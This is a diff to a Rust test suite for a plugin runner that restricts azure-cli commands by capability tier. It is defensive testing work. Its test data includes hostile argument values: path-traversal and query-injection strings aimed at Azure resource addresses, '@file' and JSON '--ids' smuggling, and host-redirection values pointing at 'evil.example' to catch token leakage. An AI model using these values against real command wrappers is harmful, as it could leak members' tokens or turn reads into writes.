@@ -14,7 +14,7 @@ use std::collections::BTreeMap;
 use std::path::Path;
 
 use pill_plugin::integration::{AuthFlow, BlockedFlag, CapabilityTier, IntegrationManifest, RuntimeMode, TriggerKind, TriggerParamKind};
-use pill_plugin::runner::{check_blocked_arg_prefixes, check_blocked_arg_substrings, check_blocked_dotted_flags, check_blocked_flag_value_suffixes, check_blocked_flags, check_blocked_flags_for_tier, check_blocked_subcommands, substitute_cursor, RunnerError};
+use pill_plugin::runner::{check_blocked_arg_prefixes, check_blocked_arg_prefixes_for_tier, check_blocked_arg_substrings, check_blocked_dotted_flags, check_blocked_flag_value_substrings, check_blocked_flag_value_suffixes, check_blocked_flags, check_blocked_flags_for_tier, check_flag_value_hosts, check_blocked_subcommands, substitute_cursor, RunnerError};
 use serde_json::{json, Value};
 
 /// The Step 0 matrix (#11666), as wired: folder, then `(subcommand,
@@ -276,7 +276,7 @@ fn refused_by(manifest: &IntegrationManifest, argv: &[String]) -> Option<Blocked
 fn refused_at(manifest: &IntegrationManifest, tier: CapabilityTier, argv: &[String]) -> Option<BlockedFlag> {
     match check_blocked_flags_for_tier(manifest, tier, argv) {
         Ok(()) => None,
-        Err(RunnerError::BlockedFlag { subcommand, flag }) => Some(manifest.runtime.blocked_flags.iter().find(|entry| entry.subcommand == subcommand && entry.flag == flag).cloned().unwrap_or(BlockedFlag { subcommand, flag, tier: None })),
+        Err(RunnerError::BlockedFlag { subcommand, flag, .. }) => Some(manifest.runtime.blocked_flags.iter().find(|entry| entry.subcommand == subcommand && entry.flag == flag).cloned().unwrap_or(BlockedFlag { subcommand, flag, tier: None })),
         Err(other) => panic!("{argv:?}: unexpected error {other:?}"),
     }
 }
@@ -639,7 +639,7 @@ fn figma_keeps_its_pinned_api_url_and_refuses_the_callers() {
         (&["publish", "--dry-run", "-ta", "x"][..], "-a"),
     ] {
         match check_blocked_flags(&manifest, &strings(argv)) {
-            Err(RunnerError::BlockedFlag { subcommand: None, flag: got }) => assert!(got == flag || (flag == "-a" && got == "-t"), "{argv:?}: {got}"),
+            Err(RunnerError::BlockedFlag { subcommand: None, flag: got, .. }) => assert!(got == flag || (flag == "-a" && got == "-t"), "{argv:?}: {got}"),
             other => panic!("{argv:?}: {other:?}"),
         }
     }
@@ -743,7 +743,7 @@ fn figma_blocks_the_subcommands_that_run_a_projects_parser() {
     }
     for (argv, flag) in [(&["-fsrc/Button.figma.tsx", "parse"][..], "-a"), (&["-fsrc/Button.tsx", "parse"][..], "-t")] {
         match check_blocked_flags(&manifest, &strings(argv)) {
-            Err(RunnerError::BlockedFlag { subcommand: None, flag: got }) => assert_eq!(got, flag, "{argv:?}"),
+            Err(RunnerError::BlockedFlag { subcommand: None, flag: got, .. }) => assert_eq!(got, flag, "{argv:?}"),
             other => panic!("{argv:?}: {other:?}"),
         }
     }
@@ -1566,7 +1566,7 @@ fn member_sign_in_read_only_lists_run_reads_alone() {
     let lists: &[ReadOnlyList] = &[
         (
             "azure",
-            &[&["account", "show"], &["group", "list"], &["vm", "list-ip-addresses"], &["resource", "list", "--resource-type", "Microsoft.Web/sites"], &["webapp", "config", "hostname", "list", "--webapp-name", "w", "-g", "rg"], &["functionapp", "plan", "list"], &["staticwebapp", "show", "-n", "s"], &["apim", "show", "-n", "a", "-g", "rg"], &["policy", "state", "list", "-g", "rg"], &["policy", "state", "summarize"], &["policy", "assignment", "list"], &["ad", "group", "member", "list", "-g", "g"], &["ad", "user", "list", "--display-name", "a"], &["aks", "show", "-g", "rg", "-n", "c"], &["acr", "repository", "show-manifests", "-n", "a", "--repository", "r", "--detail"], &["keyvault", "show", "-n", "v"], &["webapp", "log", "deployment", "show", "-n", "w", "-g", "rg"], &["storage", "blob", "list", "-c", "c", "--account-name", "a", "--auth-mode", "login"]],
+            &[&["account", "show"], &["group", "list"], &["vm", "list-ip-addresses"], &["resource", "list", "--resource-type", "Microsoft.Web/sites"], &["webapp", "config", "hostname", "list", "--webapp-name", "w", "-g", "rg"], &["functionapp", "plan", "list"], &["staticwebapp", "show", "-n", "s"], &["apim", "show", "-n", "a", "-g", "rg"], &["policy", "state", "list", "-g", "rg"], &["policy", "state", "summarize"], &["policy", "assignment", "list"], &["appservice", "plan", "show", "-g", "rg", "-n", "p"], &["containerapp", "logs", "show", "-g", "rg", "-n", "ca1"], &["keyvault", "secret", "list", "--vault-name", "v"], &["ad", "group", "member", "list", "-g", "g"], &["ad", "user", "list", "--display-name", "a"], &["aks", "show", "-g", "rg", "-n", "c"], &["acr", "repository", "show-manifests", "-n", "a", "--repository", "r", "--detail"], &["keyvault", "show", "-n", "v"], &["webapp", "log", "deployment", "show", "-n", "w", "-g", "rg"], &["storage", "blob", "list", "-c", "c", "--account-name", "a", "--auth-mode", "login"]],
             &[
                 &["group", "delete", "-n", "rg", "--yes"],
                 &["vm", "delete", "-g", "rg", "-n", "vm"],
@@ -1597,14 +1597,9 @@ fn member_sign_in_read_only_lists_run_reads_alone() {
                 // An argument goes into the address as typed: a write on
                 // another resource or Graph object, any resource's body, or
                 // another host, which is then sent the member's token.
-                &["containerapp", "logs", "show", "--type", "system", "-g", "rg1", "-n", "ca1/stop?api-version=2024-03-01&x="],
                 &["ad", "group", "member", "check", "-g", "g", "--member-id", "../users/u/revokeSignInSessions?x="],
                 &["policy", "assignment", "show", "-n", "a", "--scope", "/subscriptions/s/resourceGroups/rg/providers/Microsoft.Resources/deployments/d?api-version=2021-04-01&x="],
-                &["appservice", "plan", "show", "-g", "rg", "-n", "../../Microsoft.App/containerApps/ca1?api-version=2024-03-01&x="],
                 &["lock", "show", "-n", "l", "-g", "rg", "--resource-name", "r", "--resource-type", "vm", "--namespace", "Microsoft.Compute", "--parent", "../../Microsoft.App/containerApps/ca1?api-version=2024-03-01&x="],
-                &["keyvault", "secret", "list", "--vault-name", "evil.example?"],
-                &["keyvault", "key", "list", "--hsm-name", "evil.example#"],
-                &["keyvault", "certificate", "list", "--id", "https://evil.example/x"],
                 &["acr", "manifest", "list-metadata", r"evil%2eexample\.azurecr.io/r"],
                 &["acr", "manifest", "list-metadata", "-r", "a", "-n", "r"],
                 // A recorded write's request body.
@@ -1709,26 +1704,16 @@ fn member_sign_in_read_only_lists_run_reads_alone() {
         assert!(refused_at(&uber, CapabilityTier::ReadOnly, &argv).is_some(), "uber: {argv:?} at Read-only");
         assert_eq!(refused_at(&uber, CapabilityTier::Standard, &argv), None, "uber: {argv:?} at Standard");
     }
-    // Azure flags that show more, or name another resource or host (each
-    // value goes into the address as typed), in every spelling az 2.94.1
-    // takes: refused at Read-only, left to Standard. `=` and any case too.
+    // Azure flags that show more, in every spelling az 2.94.1 takes: refused
+    // at Read-only, left to Standard. `=` and any case too. A paging token
+    // is base64 and holds the whole address of the next request, which no
+    // rule on a value can read, so the flag itself is refused.
     let (azure, _) = load("azure");
-    let vm = "/subscriptions/s/resourceGroups/rg1/providers/Microsoft.Compute/virtualMachines/vm1/deallocate?api-version=2024-07-01&x=/y";
-    let states = "/subscriptions/s/resourceGroups/rg1/providers/Microsoft.PolicyInsights/policyStates/latest/queryResults?$expand=PolicyEvaluationDetails&x=/y";
-    let host = "https://evil.example";
+    let page = "eyJuZXh0X2xpbmsiOiAiaHR0cHM6Ly9tYW5hZ2VtZW50LmF6dXJlLmNvbS94IiwgIm9mZnNldCI6IDB9";
     let held: &[(&[&str], &str, &str, &[&str])] = &[
-        (&["policy", "state", "list"], "--resource", "--resource", &[vm, states]),
-        (&["policy", "state", "summarize"], "--resource", "--resource", &[vm, states]),
         (&["policy", "state", "list"], "--expand", "--e", &["PolicyEvaluationDetails"]),
-        (&["webapp", "log", "deployment", "show", "-n", "n", "-g", "rg"], "--deployment-id", "--dep", &["../settings?x=", "../vfs/site/wwwroot/appsettings.json?x="]),
-        (&["tag", "list"], "--resource-id", "--r", &["/subscriptions/s/resourceGroups/rg1/providers/Microsoft.App/containerApps/ca1?api-version=2024-03-01&x="]),
-        (&["storage", "blob", "list", "-c", "c", "--auth-mode", "login"], "--blob-endpoint", "--b", &[host]),
-        (&["storage", "blob", "show", "--auth-mode", "login"], "--blob-url", "--blob-u", &["https://evil.example/c/b"]),
-        (&["storage", "blob", "exists", "--auth-mode", "login"], "--blob-url", "--blob-u", &["https://evil.example/c/b"]),
-        (&["storage", "container", "list", "--auth-mode", "login"], "--blob-endpoint", "--b", &[host]),
-        (&["storage", "share", "list"], "--file-endpoint", "--f", &[host]),
-        (&["storage", "queue", "list", "--auth-mode", "login"], "--queue-endpoint", "--queu", &[host]),
-        (&["storage", "table", "list", "--auth-mode", "login"], "--table-endpoint", "--t", &[host]),
+        (&["policy", "assignment", "list", "--max-items", "5"], "--next-token", "--n", &[page]),
+        (&["network", "vnet", "list", "--max-items", "5"], "--next-token", "--n", &[page]),
     ];
     for (command, flag, from, values) in held {
         assert_eq!(refused_at(&azure, CapabilityTier::ReadOnly, &strings(command)), None, "azure: {command:?}");
@@ -1798,6 +1783,180 @@ fn member_sign_in_read_only_lists_run_reads_alone() {
     for argv in [&["network", "lb", "show", "--detail-level", "Basic"][..], &["storage", "blob", "list", "--delimiter", "/"], &["group", "show", "--name", "rg"], &["policy", "assignment", "list", "-d"]] {
         assert_eq!(refused_at(&azure, CapabilityTier::ReadOnly, &strings(argv)), None, "azure: {argv:?}");
     }
+}
+
+/// Why `argv` is refused for a caller at `tier` by any rule on its words,
+/// read in the hub's order; `None` when it runs.
+fn why_refused_at(manifest: &IntegrationManifest, tier: CapabilityTier, argv: &[String]) -> Option<String> {
+    check_blocked_subcommands(manifest, argv)
+        .and_then(|()| check_blocked_flags_for_tier(manifest, tier, argv))
+        .and_then(|()| check_blocked_arg_prefixes_for_tier(manifest, tier, argv))
+        .and_then(|()| check_blocked_arg_substrings(manifest, argv))
+        .and_then(|()| check_blocked_flag_value_substrings(manifest, Some(tier), argv))
+        .and_then(|()| check_flag_value_hosts(manifest, Some(tier), argv))
+        .and_then(|()| check_blocked_dotted_flags(manifest, argv))
+        .err()
+        .map(|err| err.to_string())
+}
+
+/// A command, a flag, its shortest spelling, a value that runs, and values
+/// that do not.
+type FlagValueCase<'a> = (&'a [&'a str], &'a str, &'a str, &'a str, &'a [&'a str]);
+
+/// `itm_01MAHTPYF76BHNARA749RRZGB3`: azure-cli 2.94.1 writes some values into
+/// the address it calls as typed. At Read-only none of them, on a listed
+/// command, reaches another resource; at every level none sends the member's
+/// token to a host Azure does not run. Each call below was run on 2.94.1 with
+/// a made-up sign-in and every request caught, and reached what it names.
+#[test]
+fn azures_values_never_aim_a_call_elsewhere() {
+    use CapabilityTier::{Admin, ReadOnly, Standard};
+    let (azure, _) = load("azure");
+    let vm = "/subscriptions/s/resourceGroups/rg1/providers/Microsoft.Compute/virtualMachines/vm1";
+    let up = "../../Microsoft.App/containerApps/ca1?api-version=2024-03-01&x=";
+    let deallocate = format!("{vm}/deallocate?api-version=2024-07-01&x=/y");
+    let states = "/subscriptions/s/resourceGroups/rg1/providers/Microsoft.PolicyInsights/policyStates/latest/queryResults?$expand=PolicyEvaluationDetails&x=/y";
+    let body = format!("{vm}?api-version=2024-07-01&x=");
+    let read_only: &[FlagValueCase<'_>] = &[
+        (&["ad", "user", "show"], "--id", "--i", "ada_example.com#EXT#@t.onmicrosoft.com", &["../applications/a?$select=key%43redentials", "u/manager", "u%2fmanager", ".."]),
+        (&["role", "assignment", "list"], "--scope", "--sc", vm, &[&body, "/subscriptions/s/resourceGroups/rg1#", "/subscriptions/s/%2e%2e/x"]),
+        (&["role", "assignment", "list"], "--resource-group", "--re", "rg", &["rg/providers/Microsoft.Web/sites/x?x=", "rg/../x"]),
+        (&["role", "definition", "list"], "--scope", "--sc", vm, &[&body]),
+        (&["role", "definition", "list"], "--resource-group", "--r", "rg", &["rg/providers/Microsoft.Web/sites/x?x="]),
+        (&["tag", "list"], "--resource-id", "--r", vm, &[&body, "/subscriptions/s/%2e%2e/x"]),
+        (&["lock", "list", "-g", "rg"], "--parent", "--p", "servers/s1", &[up, "servers/s1?x="]),
+        (&["lock", "list", "-g", "rg", "--resource-name", "n"], "--resource-type", "--resource-t", "Microsoft.Compute/virtualMachines", &["Microsoft.Compute/virtualMachines?x="]),
+        (&["lock", "list"], "--resource-name", "--resource-n", vm, &["/subscriptions/s/resourceGroups/rg/providers/Microsoft.X/y/zz/INJ?inj=1&x=/y"]),
+        (&["monitor", "metrics", "list", "--metrics", "CPU"], "--resource", "--resource", vm, &[&body]),
+        (&["monitor", "metrics", "list-definitions"], "--resource", "--resource", vm, &[&body]),
+        (&["monitor", "metrics", "list", "--resource", "vm1"], "--resource-type", "--resource-t", "Microsoft.Compute/virtualMachines", &["virtualMachines?x="]),
+        (&["monitor", "metrics", "list", "--resource", "vm1"], "--resource-parent", "--resource-p", "servers/s1", &["a/b?x="]),
+        (&["monitor", "metrics", "list", "--resource", "vm1"], "--resource-namespace", "--resource-n", "Microsoft.Compute", &["Microsoft.Compute?x=", "../x"]),
+        (&["monitor", "metrics", "list", "--resource", "vm1"], "--resource-group", "--resource-g", "rg", &["rg?x=", "rg/../x"]),
+        (&["webapp", "log", "deployment", "list", "-g", "rg"], "--name", "--n", "w", &["../settings?x="]),
+        (&["webapp", "log", "deployment", "show", "-n", "w", "-g", "rg"], "--deployment-id", "--dep", "d1", &["../settings?x=", "../vfs/site/wwwroot/appsettings.json?x="]),
+        (&["acr", "repository", "show", "-n", "a"], "--repository", "--rep", "team/app", &["../x?y=", "r%2f..%2fx"]),
+        (&["acr", "repository", "show", "-n", "a"], "--image", "--i", "team/app@sha256:ab", &["../x?y="]),
+        (&["policy", "state", "list"], "--resource", "--resource", vm, &[&deallocate, states]),
+        (&["policy", "state", "summarize"], "--resource", "--resource", vm, &[&deallocate, states]),
+        (&["policy", "state", "list", "--resource", "vm1"], "--parent", "--pa", "servers/s1", &["servers/s1?x="]),
+        (&["policy", "state", "list", "--resource", "vm1"], "--namespace", "--n", "Microsoft.Compute", &["Microsoft.Compute/a?x="]),
+        (&["policy", "state", "list", "--resource", "vm1"], "--resource-type", "--resource-t", "virtualMachines", &["virtualMachines?x="]),
+        (&["appservice", "plan", "show", "-g", "rg"], "--name", "--n", "p", &[up]),
+        (&["appservice", "plan", "show", "-n", "p"], "--resource-group", "--r", "rg", &["rg/x?x="]),
+        (&["appservice", "plan", "show"], "--ids", "--i", "/subscriptions/s/resourceGroups/rg/providers/Microsoft.Web/serverfarms/p", &["/subscriptions/s/resourceGroups/rg/providers/Microsoft.Web/serverfarms/p?x="]),
+        (&["containerapp", "logs", "show", "-g", "rg"], "--name", "--n", "ca1", &["ca1/stop?api-version=2024-03-01&x="]),
+        (&["containerapp", "logs", "show", "-n", "ca1"], "--resource-group", "--res", "rg", &["rg/x?x="]),
+        (&["containerapp", "logs", "show", "-g", "rg", "-n", "ca1"], "--revision", "--rev", "ca1--r1", &["r1/restart?x="]),
+        (&["containerapp", "logs", "show", "-g", "rg", "-n", "ca1"], "--replica", "--rep", "ca1--r1-x", &["r1?x="]),
+        (&["containerapp", "logs", "show", "-g", "rg", "-n", "ca1"], "--container", "--co", "c1", &["c1?x=", "../x", "c/y"]),
+    ];
+    let spelt = |flag: &str, from: &str, value: &str| -> Vec<Vec<String>> {
+        let whole = (from.len()..=flag.len()).map(|end| flag[..end].to_owned()).chain([flag.to_uppercase()]);
+        whole.flat_map(|name| [vec![format!("{name}={value}")], vec![name, value.to_owned()]]).collect()
+    };
+    for (command, flag, from, good, bad) in read_only {
+        for words in spelt(flag, from, good) {
+            let argv = [strings(command), words].concat();
+            assert!(azure.runtime.tier_allows(ReadOnly, &argv), "{argv:?} is on the list");
+            // `--n` alone is also how az reads `--next-token`.
+            if !argv.iter().any(|word| word.eq_ignore_ascii_case("--n") || word.to_ascii_lowercase().starts_with("--n=")) {
+                assert_eq!(why_refused_at(&azure, ReadOnly, &argv), None, "{argv:?}");
+            }
+        }
+        for value in *bad {
+            for words in spelt(flag, from, value) {
+                let argv = [strings(command), words].concat();
+                assert!(why_refused_at(&azure, ReadOnly, &argv).is_some(), "{argv:?} at Read-only");
+                assert_eq!(why_refused_at(&azure, Standard, &argv), None, "{argv:?} at Standard: the member's own rights, on Azure's own host");
+            }
+        }
+    }
+    for argv in [&["appservice", "plan", "show", "-g", "rg", "-n", up][..], &["appservice", "plan", "show", "-g", "rg", "-n../x"], &["containerapp", "logs", "show", "-n", "a", "-g", "rg/x?y="], &["role", "assignment", "list", "-g=rg/x"], &["acr", "repository", "show", "-n", "a", "-t", "../x"], &["appservice", "plan", "show", "--ids", "/subscriptions/s/a", "/subscriptions/s/b?x="], &["appservice", "plan", "show", "--ids", "/subscriptions/s/a", "-1", "/subscriptions/s/b?x="], &["appservice", "plan", "show", "--ids", "/subscriptions/s/a", " --x", "/subscriptions/s/b?x="]] {
+        assert!(why_refused_at(&azure, ReadOnly, &strings(argv)).is_some(), "{argv:?} at Read-only");
+    }
+    // az joins the `--ids` words from a lone `[` to its `]` into one JSON text,
+    // so the ID can sit in a word that reads as another flag with its value
+    // (`--zz=a b...`). The `[` is what is refused, however the flag is spelt.
+    let hidden = r#"--zz=a b","id":"/subscriptions/s/resourceGroups/rg?api-version=2021-04-01&x=/providers/Microsoft.Web/serverfarms/p"}"#;
+    let plan = "/subscriptions/s/resourceGroups/rg/providers/Microsoft.Web/serverfarms/p";
+    for ids in [&["--ids", "[", r#"{"x":""#, hidden, "]"][..], &["--ids=[", r#"{"x":""#, hidden, "]"], &["--i", "[", r#"{"x":""#, hidden, "]"], &["--ids", plan, "[", r#"{"x":""#, hidden, "]"]] {
+        let argv = [strings(&["appservice", "plan", "show"]), strings(ids)].concat();
+        assert!(why_refused_at(&azure, ReadOnly, &argv).is_some_and(|why| why.contains("`[`")), "{argv:?} at Read-only");
+        assert_eq!(why_refused_at(&azure, Standard, &argv), None, "{argv:?} at Standard");
+    }
+    assert_eq!(why_refused_at(&azure, ReadOnly, &strings(&["appservice", "plan", "show", "--ids", plan, plan])), None, "several plain IDs");
+
+    // An `@<file>` word holds what the file does, past every rule above:
+    // refused at Read-only, in use at Standard.
+    for argv in [&["policy", "state", "list", "@/tmp/f"][..], &["ad", "user", "show", "--id", "@f"], &["ad", "user", "show", "--id=@f"], &["tag", "list", "@f"]] {
+        assert!(why_refused_at(&azure, ReadOnly, &strings(argv)).is_some_and(|why| why.contains("starting with `@`")), "{argv:?} at Read-only");
+        assert_eq!(why_refused_at(&azure, Standard, &strings(argv)), None, "{argv:?} at Standard");
+    }
+    assert_eq!(why_refused_at(&azure, ReadOnly, &strings(&["ad", "user", "show", "--id", "ada@example.com"])), None);
+    for argv in [&["deployment", "group", "create", "-g", "rg", "--parameters", "@params.json"][..], &["webapp", "config", "appsettings", "set", "-n", "w", "--settings", "K=@Microsoft.KeyVault(SecretUri=x)"]] {
+        assert_eq!(why_refused_at(&azure, Standard, &strings(argv)), None, "{argv:?}");
+    }
+    assert!(why_refused_at(&azure, Standard, &strings(&["group", "list", "@-"])).is_some(), "stdin is refused at every level still");
+
+    // The member's token goes to Azure's hosts alone, whatever the level.
+    let name = ["evil.example?", "evil.example#", "evil.example/", "evil.example:443/", r"evil%2eexample\", r"evil.example\", "evil.example\t/"];
+    let address = ["https://evil.example/a/b", "evil.example", "HTTPS://evil.example", "http://evil.example", "https://x.vault.azure.net@evil.example", r"https://evil.example\.vault.azure.net", "https://evil.example?.core.windows.net", "https://evil.example#.batch.azure.com", "https://evil.example/.azconfig.io"];
+    let everywhere: &[FlagValueCase<'_>] = &[
+        (&["keyvault", "secret", "list"], "--vault-name", "--va", "my-vault", &name),
+        (&["keyvault", "certificate", "show", "-n", "c"], "--vault-name", "--va", "my-vault", &name),
+        (&["keyvault", "key", "list"], "--hsm-name", "--hs", "my-hsm", &name),
+        (&["keyvault", "secret", "show"], "--id", "--i", "https://my-vault.vault.azure.net/secrets/s/v1", &address),
+        (&["keyvault", "key", "show"], "--id", "--i", "https://my-hsm.managedhsm.azure.net/keys/k", &address),
+        (&["keyvault", "certificate", "list"], "--id", "--i", "https://my-vault.vault.azure.net", &address),
+        (&["keyvault", "setting", "list"], "--id", "--i", "https://my-hsm.managedhsm.azure.net", &address),
+        (&["keyvault", "role", "assignment", "list"], "--id", "--i", "https://my-hsm.managedhsm.azure.net", &address),
+        (&["storage", "container", "list", "--auth-mode", "login"], "--blob-endpoint", "--b", "https://acct.blob.core.windows.net", &address),
+        (&["storage", "blob", "show", "--auth-mode", "login"], "--blob-url", "--blob-u", "https://acct.blob.core.windows.net/c/b?snapshot=x", &address),
+        (&["storage", "queue", "list", "--auth-mode", "login"], "--queue-endpoint", "--queu", "https://acct.queue.core.windows.net/", &address),
+        (&["storage", "table", "list", "--auth-mode", "login"], "--table-endpoint", "--t", "https://acct.table.core.windows.net", &address),
+        (&["storage", "share", "list"], "--file-endpoint", "--f", "https://acct.z1.file.storage.azure.net", &address),
+        (&["storage", "file", "upload", "--source", "f", "--auth-mode", "login", "--enable-file-backup-request-intent"], "--file-url", "--file-u", "https://acct.file.core.windows.net/share/f.txt", &address),
+        (&["storage", "logging", "show", "--account-name", "a"], "--service-endpoint", "--service-", "https://acct.blob.core.windows.net", &address),
+        (&["storage", "metrics", "update", "--services", "b"], "--service-endpoint", "--service-", "https://acct.blob.core.windows.net", &address),
+        (&["storage", "cors", "list", "--account-name", "a"], "--service-endpoint", "--service-", "https://acct.queue.core.windows.net/", &address),
+        (&["cosmosdb", "database", "list", "-n", "a", "-g", "rg"], "--url-connection", "--u", "https://acct.documents.azure.com:443/", &address),
+        (&["cosmosdb", "collection", "show", "-n", "a"], "--url-connection", "--u", "https://acct.documents.azure.com", &address),
+        (&["storage", "account", "encryption-scope", "list", "--account-name", "a"], "--marker", "--mar", "https://management.azure.com/subscriptions/s/x?$skipToken=y", &address),
+        (&["synapse", "notebook", "list"], "--workspace-name", "--w", "my-workspace", &name),
+        (&["dls", "fs", "list", "--path", "/"], "--account", "--ac", "mylake", &name),
+        (&["batch", "pool", "list"], "--account-endpoint", "--account-e", "https://acct.westus.batch.azure.com", &address),
+        (&["appconfig", "kv", "list", "--auth-mode", "login"], "--endpoint", "--e", "https://my-config.azconfig.io", &address),
+        (&["appconfig", "kv", "import", "-s", "appconfig"], "--src-endpoint", "--src-e", "https://my-config.azconfig.io", &address),
+        (&["appconfig", "kv", "export", "-d", "appconfig"], "--dest-endpoint", "--dest-e", "https://my-config.azconfig.io", &address),
+        (&["vm", "secret", "add", "-g", "rg", "-n", "vm"], "--keyvault", "--k", "/subscriptions/s/resourceGroups/rg/providers/Microsoft.KeyVault/vaults/v", &["evil.example?", "evil.example#", r"evil%2eexample\"]),
+    ];
+    for (command, flag, from, good, bad) in everywhere {
+        for tier in [ReadOnly, Standard, Admin] {
+            for words in spelt(flag, from, good) {
+                assert_eq!(why_refused_at(&azure, tier, &[strings(command), words.clone()].concat()), None, "{command:?} {words:?} at {tier:?}");
+            }
+            for words in bad.iter().flat_map(|value| spelt(flag, from, value)) {
+                let why = why_refused_at(&azure, tier, &[strings(command), words.clone()].concat());
+                assert!(why.as_ref().is_some_and(|why| !why.contains("evil")), "{command:?} {words:?} at {tier:?}: {why:?}");
+            }
+        }
+    }
+    // The registry given as an address, without a flag, skips az's check of
+    // its name; given by `-r` it does not.
+    for argv in [&["acr", "manifest", "list-metadata", r"evil%2eexample\.azurecr.io/r"][..], &["acr", "manifest", "show", "evil#x.azurecr.io/r:t"], &["acr", "manifest", "delete", "-y", "3232235777?.azurecr.io/r:t"], &["acr", "manifest", "metadata", "show", "-o", "json", "reg.azurecr.io/r:t"]] {
+        assert!(why_refused_at(&azure, Standard, &strings(argv)).is_some(), "{argv:?}");
+    }
+    for argv in [&["acr", "manifest", "show", "-r", "myreg", "-n", "team/app:v1"][..], &["acr", "build", "-r", "myreg", "-t", "myreg.azurecr.io/app:v1", "."], &["keyvault", "private-endpoint-connection", "show", "--id", "/subscriptions/s/x"], &["storage", "blob", "upload", "--file", "a/b", "-c", "c", "-n", "x/y?z"], &["keyvault", "secret", "set", "--vault-name", "v", "-n", "s", "--value", "a/b?c#d%"], &["keyvault", "secret", "set", "--vault-name", "v", "-n", "s", "--value=a / b"], &["storage", "logging", "update", "--services", "b", "--log", "r", "--retention", "7"], &["storage", "file", "upload", "--file-mode", "0644"], &["cosmosdb", "sql", "container", "create", "--u", "@policy.json"]] {
+        assert_eq!(why_refused_at(&azure, Standard, &strings(argv)), None, "{argv:?}");
+    }
+}
+
+/// Only Azure names the rules on a flag's value: a new one is looked at here.
+#[test]
+fn only_azure_holds_flag_values_and_hosts() {
+    let named: Vec<String> = every_built_in().into_iter().filter(|(_, manifest)| !(manifest.runtime.blocked_flag_value_substrings.is_empty() && manifest.runtime.flag_value_hosts.is_empty() && manifest.runtime.tier_blocked_arg_prefixes.is_empty())).map(|(folder, _)| folder).collect();
+    assert_eq!(named, strings(&["azure"]));
 }
 
 /// `itm_01MAGMPQAF4YGT20F68XZFDRYD`: at Read-only Bitwarden and OpenBao name
